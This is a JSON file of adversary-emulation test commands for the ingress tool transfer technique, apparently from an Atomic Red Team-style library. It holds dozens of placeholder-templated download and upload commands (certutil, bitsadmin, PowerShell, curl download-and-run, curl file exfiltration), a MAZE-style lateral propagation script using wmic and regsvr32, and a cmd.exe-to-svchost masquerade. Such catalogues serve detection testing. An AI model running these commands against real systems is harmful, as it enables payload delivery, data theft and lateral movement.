@@ -1,0 +1,241 @@
+{
+  "ID": "T1105",
+  "Title": "Ingress Tool Transfer",
+  "Description": "Adversaries transfer tools or files from an external system into a compromised environment, using built-in utilities, scripting engines, or LOLBins (e.g. rsync, scp, sftp, curl, certutil, BITSAdmin, PowerShell, whois, finger, replace.exe, certreq, wscript, sqlcmd, PrintBrm, GUP, nimgrab, IMEWDBLD, OneDrive updater, kubectl) to download or copy malicious payloads onto a target host.",
+  "atomic_tests": [
+    {
+      "title": "rsync remote file copy (push)",
+      "auto_generated_guid": "0fc6e977-cb12-44f6-b263-2824ba917409",
+      "description": "Uses rsync to push a local directory of files to a remote host.",
+      "command": "rsync -r #{local_path} #{username}@#{remote_host}:#{remote_path}\n"
+    },
+    {
+      "title": "rsync remote file copy (pull)",
+      "auto_generated_guid": "3180f7d5-52c0-4493-9ea0-e3431a84773f",
+      "description": "Uses rsync to pull a remote directory of files down to the local host.",
+      "command": "rsync -r #{username}@#{remote_host}:#{remote_path} #{local_path}\n"
+    },
+    {
+      "title": "scp remote file copy (push)",
+      "auto_generated_guid": "83a49600-222b-4866-80a0-37736ad29344",
+      "description": "Uses scp to push a local file to a remote host.",
+      "command": "scp #{local_file} #{username}@#{remote_host}:#{remote_path}\n"
+    },
+    {
+      "title": "scp remote file copy (pull)",
+      "auto_generated_guid": "b9d22b9a-9778-4426-abf0-568ea64e9c33",
+      "description": "Uses scp to pull a remote file down to the local host.",
+      "command": "scp #{username}@#{remote_host}:#{remote_file} #{local_path}\n"
+    },
+    {
+      "title": "sftp remote file copy (push)",
+      "auto_generated_guid": "f564c297-7978-4aa9-b37a-d90477feea4e",
+      "description": "Uses sftp with a heredoc 'put' command to push a local file to a remote host.",
+      "command": "sftp #{username}@#{remote_host}:#{remote_path} <<< $'put #{local_file}'\n"
+    },
+    {
+      "title": "sftp remote file copy (pull)",
+      "auto_generated_guid": "0139dba1-f391-405e-a4f5-f3989f2c88ef",
+      "description": "Uses sftp to pull a remote file down to the local host.",
+      "command": "sftp #{username}@#{remote_host}:#{remote_file} #{local_path}\n"
+    },
+    {
+      "title": "certutil download (urlcache)",
+      "auto_generated_guid": "dd3b61dd-7bbc-48cd-ab51-49ad1a776df0",
+      "description": "Uses certutil's -urlcache option to download a remote file via cmd.exe.",
+      "command": "cmd /c certutil -urlcache -split -f #{remote_file} #{local_path}\n"
+    },
+    {
+      "title": "certutil download (verifyctl)",
+      "auto_generated_guid": "ffd492e3-0455-4518-9fb1-46527c9f241b",
+      "description": "Uses certutil's -verifyctl option to download a remote file into a date-stamped directory and moves the result to the target path.",
+      "command": "$datePath = \"certutil-$(Get-Date -format yyyy_MM_dd)\"\nNew-Item -Path $datePath -ItemType Directory\nSet-Location $datePath\ncertutil -verifyctl -split -f #{remote_file}\nGet-ChildItem | Where-Object {$_.Name -notlike \"*.txt\"} | Foreach-Object { Move-Item $_.Name -Destination #{local_path} }\n"
+    },
+    {
+      "title": "Windows - BITSAdmin BITS Download",
+      "auto_generated_guid": "a1921cd3-9a2d-47d5-a891-f1d0f2a7a31b",
+      "description": "Uses bitsadmin.exe to schedule a BITS transfer job that downloads a remote file.",
+      "command": "C:\\Windows\\System32\\bitsadmin.exe /transfer #{bits_job_name} /Priority HIGH #{remote_file} #{local_path}\n"
+    },
+    {
+      "title": "Windows - PowerShell Download",
+      "auto_generated_guid": "42dc4460-9aa6-45d3-b1a6-3955d34e1fe8",
+      "description": "Uses PowerShell's System.Net.WebClient.DownloadFile method to download a remote payload.",
+      "command": "(New-Object System.Net.WebClient).DownloadFile(\"#{remote_file}\", \"#{destination_path}\")\n"
+    },
+    {
+      "title": "OSTAP Worming Activity",
+      "auto_generated_guid": "2ca61766-b456-4fcf-a35a-1233685e1cad",
+      "description": "Generates a JScript file via FileSystemObject and executes it with CScript to emulate OSTap's self-copying worming behavior across shares.",
+      "command": "pushd #{destination_path}\necho var fileObject = WScript.createobject(\"Scripting.FileSystemObject\");var newfile = fileObject.CreateTextFile(\"AtomicTestFileT1105.js\", true);newfile.WriteLine(\"This is an atomic red team test file for T1105. It simulates how OSTap worms accross network shares and drives.\");newfile.Close(); > AtomicTestT1105.js\nCScript.exe AtomicTestT1105.js //E:JScript\ndel AtomicTestT1105.js /Q >nul 2>&1\ndel AtomicTestFileT1105.js /Q >nul 2>&1\npopd\n"
+    },
+    {
+      "title": "svchost writing a file to a UNC path",
+      "auto_generated_guid": "fa5a2759-41d7-4e13-a19c-e8f28a53566f",
+      "description": "Renames cmd.exe to svchost.exe and executes it to write output to a UNC file path, emulating a masquerading svchost process touching a network share.",
+      "command": "copy C:\\Windows\\System32\\cmd.exe C:\\svchost.exe\nC:\\svchost.exe /c echo T1105 > \\\\localhost\\c$\\T1105.txt\n"
+    },
+    {
+      "title": "Download a File with Windows Defender MpCmdRun.exe",
+      "auto_generated_guid": "815bef8b-bf91-4b67-be4c-abe4c2a94ccc",
+      "description": "Uses Windows Defender's MpCmdRun.exe -DownloadFile option to retrieve a remote file.",
+      "command": "cd \"%ProgramData%\\Microsoft\\Windows Defender\\platform\\4.18*\"\nMpCmdRun.exe -DownloadFile -url #{remote_file} -path #{local_path}\n"
+    },
+    {
+      "title": "whois file download",
+      "auto_generated_guid": "c99a829f-0bb8-4187-b2c6-d47d1df74cab",
+      "description": "Uses the whois utility with a timeout to query a remote host/port and redirect the response into a local file.",
+      "command": "timeout --preserve-status #{timeout} whois -h #{remote_host} -p #{remote_port} \"#{query}\" > #{output_file}\n"
+    },
+    {
+      "title": "File Download via PowerShell",
+      "auto_generated_guid": "54a4daf1-71df-4383-9ba7-f1a295d8b6d2",
+      "description": "Uses PowerShell's WebClient.DownloadString to fetch remote content, writes it to a file, and opens it.",
+      "command": "(New-Object Net.WebClient).DownloadString('#{target_remote_file}') | Out-File #{output_file}; Invoke-Item #{output_file}\n"
+    },
+    {
+      "title": "File download with finger.exe on Windows",
+      "auto_generated_guid": "5f507e45-8411-4f99-84e7-e38530c45d01",
+      "description": "Uses finger.exe to simulate an attempted file download/transfer via the finger protocol.",
+      "command": "finger base64_filedata@#{remote_host}\n"
+    },
+    {
+      "title": "Download a file with IMEWDBLD.exe",
+      "auto_generated_guid": "1a02df58-09af-4064-a765-0babe1a0d1e2",
+      "description": "Uses the built-in IMEWDBLD.exe binary to fetch a remote file as a LOLBin download technique.",
+      "command": "$imewdbled = $env:SystemRoot + \"\\System32\\IME\\SHARED\\IMEWDBLD.exe\"\n& $imewdbled #{remote_url}\n"
+    },
+    {
+      "title": "Curl Download File",
+      "auto_generated_guid": "2b080b99-0deb-4d51-af0f-833d37c4ca6a",
+      "description": "Uses curl.exe to download a remote DLL and write it to several different filesystem locations.",
+      "command": "#{curl_path} -k #{file_download} -o c:\\users\\public\\music\\allthethingsx64.dll\n#{curl_path} -k #{file_download} --output c:\\users\\public\\music\\allthethingsx64.dll\n#{curl_path} -k #{file_download} -o c:\\programdata\\allthethingsx64.dll\n#{curl_path} -k #{file_download} -o %Temp%\\allthethingsx64.dll\n"
+    },
+    {
+      "title": "Curl Upload File",
+      "auto_generated_guid": "635c9a38-6cbf-47dc-8615-3810bc1167cf",
+      "description": "Uses curl.exe with several upload-style flags to exfiltrate a local file to a remote destination.",
+      "command": "#{curl_path} -T #{file_path} #{remote_destination}\n#{curl_path} --upload-file #{file_path} #{remote_destination}\n#{curl_path} -d #{file_path} #{remote_destination}\n#{curl_path} --data #{file_path} #{remote_destination}\n"
+    },
+    {
+      "title": "Download a file with Microsoft Connection Manager Auto-Download",
+      "auto_generated_guid": "d239772b-88e2-4a2e-8473-897503401bcc",
+      "description": "Executes a batch script via cmdl32.exe to abuse the Connection Manager profile installer for downloading an arbitrary file.",
+      "command": "\"#{Path_to_file}\" 1>NUL \n"
+    },
+    {
+      "title": "MAZE Propagation Script",
+      "auto_generated_guid": "70f4d07c-5c3e-4d53-bb0a-cdf3ada14baf",
+      "description": "Emulates MAZE ransomware propagation by iterating a machine list, testing connectivity, and copying a binary to each reachable host's admin share before invoking it remotely via WMIC/regsvr32.",
+      "command": "$machine_list = \"PathToAtomicsFolder\\..\\ExternalPayloads\\T1105MachineList.txt\"\n$offline_list = \"PathToAtomicsFolder\\..\\ExternalPayloads\\T1105OfflineHosts.txt\"\n$completed_list = \"PathToAtomicsFolder\\..\\ExternalPayloads\\T1105CompletedHosts.txt\"\nforeach ($machine in get-content -path \"$machine_list\")\n{if (test-connection -Count 1 -computername $machine -quiet) \n{cmd /c copy \"#{binary_file}\" \"\\\\$machine\\#{remote_drive_letter}$#{exe_remote_folder}\"\necho $machine >> \"$completed_list\"\nwmic /node: \"$machine\" process call create \"regsvr32.exe /i #{remote_drive_letter}:#{exe_remote_folder}\"}\nelse\n{echo $machine >> \"$offline_list\"}}\n"
+    },
+    {
+      "title": "Printer Migration Command-Line Tool UNC share folder into a zip file",
+      "auto_generated_guid": "49845fc1-7961-4590-a0f0-3dbcf065ae7e",
+      "description": "Uses PrintBrm.exe to back up a UNC-located folder into a local ZIP archive.",
+      "command": "del %TEMP%\\PrintBrm.zip >nul 2>&1 \n#{Path_PrintBrm} -b -d #{Path_unc}  -f %TEMP%\\PrintBrm.zip -O FORCE\n"
+    },
+    {
+      "title": "Lolbas replace.exe use to copy file",
+      "auto_generated_guid": "54782d65-12f0-47a5-b4c1-b70ee23de6df",
+      "description": "Uses the replace.exe LOLBin to copy a CAB file from a local path into the temp directory.",
+      "command": "del %TEMP%\\redcanary.cab >nul 2>&1\n#{Path_replace} \"#{replace_cab}\" %TEMP% /A\n"
+    },
+    {
+      "title": "Lolbas replace.exe use to copy UNC file",
+      "auto_generated_guid": "ed0335ac-0354-400c-8148-f6151d20035a",
+      "description": "Uses the replace.exe LOLBin to copy a CAB file from a UNC path into the temp directory.",
+      "command": "del %TEMP%\\redcanary.cab >nul 2>&1\n#{Path_replace} #{replace_cab} %TEMP% /A\n"
+    },
+    {
+      "title": "certreq download",
+      "auto_generated_guid": "6fdaae87-c05b-42f8-842e-991a74e8376b",
+      "description": "Uses certreq.exe's -Post option to download a remote file.",
+      "command": "certreq.exe -Post -config #{remote_file} c:\\windows\\win.ini #{local_path}"
+    },
+    {
+      "title": "Download a file using wscript",
+      "auto_generated_guid": "97116a3f-efac-4b26-8336-b9cb18c45188",
+      "description": "Runs a local VBScript file via wscript.exe that downloads a remote file.",
+      "command": "wscript.exe \"#{vbscript_file}\"\n"
+    },
+    {
+      "title": "Linux Download File and Run",
+      "auto_generated_guid": "bdc373c5-e9cf-4563-8a7b-a9ba720a90f3",
+      "description": "Uses curl to download a remote shell script, makes it executable, and runs it via bash.",
+      "command": "curl -sO #{remote_url}; chmod +x #{payload_name} | bash #{payload_name}\n"
+    },
+    {
+      "title": "Nimgrab - Transfer Files",
+      "auto_generated_guid": "b1729c57-9384-4d1c-9b99-9b220afb384e",
+      "description": "Uses the nimgrab.exe utility to download a remote file to a destination path.",
+      "command": "cmd /c \"PathToAtomicsFolder\\..\\ExternalPayloads\\nimgrab.exe\" #{remote_file} #{destination_path}\n"
+    },
+    {
+      "title": "iwr or Invoke Web-Request download",
+      "auto_generated_guid": "c01cad7f-7a4c-49df-985e-b190dcf6a279",
+      "description": "Uses PowerShell's Invoke-WebRequest (iwr) -URI option via cmd to download a remote file.",
+      "command": "powershell.exe iwr -URI #{remote_file} -Outfile #{local_path}\n"
+    },
+    {
+      "title": "Arbitrary file download using the Notepad++ GUP.exe binary",
+      "auto_generated_guid": "66ee226e-64cb-4dae-80e3-5bf5763e4a51",
+      "description": "Uses the signed Notepad++ updater GUP.exe to download and unzip an arbitrary remote ZIP file.",
+      "command": "mkdir \"c:\\Temp\"\ncd #{working_dir}\nGUP.exe -unzipTo \"\" \"C:\\Temp\" \"Sample #{target_file_url} #{target_file_sha256}\"\n"
+    },
+    {
+      "title": "File download via nscurl",
+      "auto_generated_guid": "5bcefe5f-3f30-4f1c-a61a-8d7db3f4450c",
+      "description": "Uses macOS nscurl with insecure certificate checking disabled to download and write a remote file.",
+      "command": "nscurl -k \"#{remote_file}\" -o \"#{destination_path}\""
+    },
+    {
+      "title": "File Download with Sqlcmd.exe",
+      "auto_generated_guid": "6934c16e-0b3a-4e7f-ab8c-c414acd32181",
+      "description": "Abuses sqlcmd.exe's -i/-o flags to download a remote file and write it locally.",
+      "command": "sqlcmd -i #{remote_url} -o #{local_file_path}"
+    },
+    {
+      "title": "Remote File Copy using PSCP",
+      "auto_generated_guid": "c82b1e60-c549-406f-9b00-0a8ae31c9cfe",
+      "description": "Creates a dummy zip file and uses pscp.exe to copy it to a remote SCP target location.",
+      "command": "fsutil file createnew C:\\Temp\\T1105_scp.zip 1048576\necho y | #{pscp_binary} -P #{scp_port} -pw #{scp_password} #{exfil_package} #{scp_user}@#{target_location}:#{target_filename}\n"
+    },
+    {
+      "title": "Windows push file using scp.exe",
+      "auto_generated_guid": "2a4b0d29-e5dd-4b66-b729-07423ba1cd9d",
+      "description": "Creates a local test file and uses Windows' native scp.exe to push it to a remote host.",
+      "command": "# Check if the folder exists, create it if it doesn't\n$folderPath = \"#{local_path}\"\nif (-Not (Test-Path -Path $folderPath)) {\n    New-Item -Path $folderPath -ItemType Directory\n}\n\n# Create the file\n$filePath = Join-Path -Path $folderPath -ChildPath \"#{file_name}\"\nNew-Item -Path $filePath -ItemType File -Force\nWrite-Output \"File created: $filePath\"\n\n# Attack command\nscp.exe #{local_path}\\#{file_name} #{username}@#{remote_host}:#{remote_path}\n"
+    },
+    {
+      "title": "Windows pull file using scp.exe",
+      "auto_generated_guid": "401667dc-05a6-4da0-a2a7-acfe4819559c",
+      "description": "Uses Windows' native scp.exe to pull a remote file down to the local host.",
+      "command": "scp.exe #{username}@#{remote_host}:#{remote_path} #{local_path}\n"
+    },
+    {
+      "title": "Windows push file using sftp.exe",
+      "auto_generated_guid": "205e676e-0401-4bae-83a5-94b8c5daeb22",
+      "description": "Creates a local test file and pipes a 'put' command into Windows' native sftp.exe to push it to a remote host.",
+      "command": "# Check if the folder exists, create it if it doesn't\n$folderPath = \"#{local_path}\"\nif (-Not (Test-Path -Path $folderPath)) {\n    New-Item -Path $folderPath -ItemType Directory\n}\n# Create the file\n$filePath = Join-Path -Path $folderPath -ChildPath \"#{file_name}\"\nNew-Item -Path $filePath -ItemType File -Force\nWrite-Output \"File created: $filePath\"\n# Attack command\necho \"put #{local_path}\\#{file_name}\" | sftp #{username}@#{remote_host}:#{remote_path}\n"
+    },
+    {
+      "title": "Windows pull file using sftp.exe",
+      "auto_generated_guid": "3d25f1f2-55cb-4a41-a523-d17ad4cfba19",
+      "description": "Uses Windows' native sftp.exe to pull a remote file down to the local host.",
+      "command": "sftp.exe #{username}@#{remote_host}:#{remote_path} #{local_path}\n"
+    },
+    {
+      "title": "Download a file with OneDrive Standalone Updater",
+      "auto_generated_guid": "3dd6a6cf-9c78-462c-bd75-e9b54fc8925b",
+      "description": "Sets OneDrive update-related registry keys to a malicious URL and launches OneDriveStandaloneUpdater.exe to coerce it into downloading the file.",
+      "command": "if (-not (Test-Path \"#{onedrive_path}\")) {\n    Write-Host \"OneDriveStandaloneUpdater.exe not found at #{onedrive_path}. Test cannot continue.\"\n    exit 1\n}\n\nNew-Item -Path \"HKCU:\\Software\\Microsoft\\OneDrive\\UpdateOfficeConfig\" -Force | Out-Null\nSet-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\OneDrive\\UpdateOfficeConfig\" -Name \"UpdateRingSettingURLFromOC\" -Value \"#{remote_url}\" -Type String -Force\nSet-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\OneDrive\\UpdateOfficeConfig\" -Name \"ODSUUpdateXMLUrlFromOC\" -Value \"#{remote_url}\" -Type String -Force\nSet-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\OneDrive\\UpdateOfficeConfig\" -Name \"UpdateXMLUrlFromOC\" -Value \"#{remote_url}\" -Type String -Force\nSet-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\OneDrive\\UpdateOfficeConfig\" -Name \"UpdateOfficeConfigTimestamp\" -Value 99999999999 -Type QWord -Force\n\n# Run OneDrive Standalone Updater\n& \"#{onedrive_path}\"\n"
+    },
+    {
+      "title": "Curl Insecure Connection from a Pod",
+      "auto_generated_guid": "7e2ad0db-1efa-4af2-a77c-bc6e87d7b3f3",
+      "description": "Runs a Kubernetes pod that executes curl with insecure TLS flags against a remote URL to simulate ingress tool transfer from a container.",
+      "command": "kubectl run #{pod_name} --image=#{image_name} --restart=Never --rm -it -- curl -ksL #{remote_url}\n"
+    }
+  ]
+}
